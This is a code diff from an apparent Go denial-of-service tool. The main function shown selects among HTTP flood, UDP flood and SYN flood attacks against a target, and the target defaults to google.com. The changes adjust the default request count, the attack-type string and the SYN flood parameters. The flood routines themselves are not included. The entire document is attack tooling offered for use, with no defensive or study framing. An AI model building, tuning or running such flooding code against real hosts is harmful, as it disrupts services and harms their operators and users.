@@ -15,7 +15,7 @@ func main() {
 	target := flag.String("t", "google.com", "Target")
 	port := flag.Int("p", 80, "Port")
 	httpmethod := flag.String("ht", "GET", "HTTP method")
-	requests := flag.Int("r", 100, "Number of requests")
+	requests := flag.Int("r", 5, "Number of requests")
 	reqsize := flag.Int("s", 10, "Request size")
 	flag.Parse()
 
@@ -24,10 +24,10 @@ func main() {
 	// check for attack type
 	if *attackmethod == "HTTP" {
 		httpFlood.HTTPflood(*target, *httpmethod, *requests, *reqsize)
-	} else if *attackmethod == "udp" {
+	} else if *attackmethod == "UDP" {
 		udpFlood.DOS(*target, 6)
 	} else if *attackmethod == "SYN" {
-		synFlood.DOS(*target, *port, 2)
+		synFlood.DOS(*target, *port, 6, *reqsize)
 	} else {
 		print("Invalid attack type")
 		os.Exit(1)
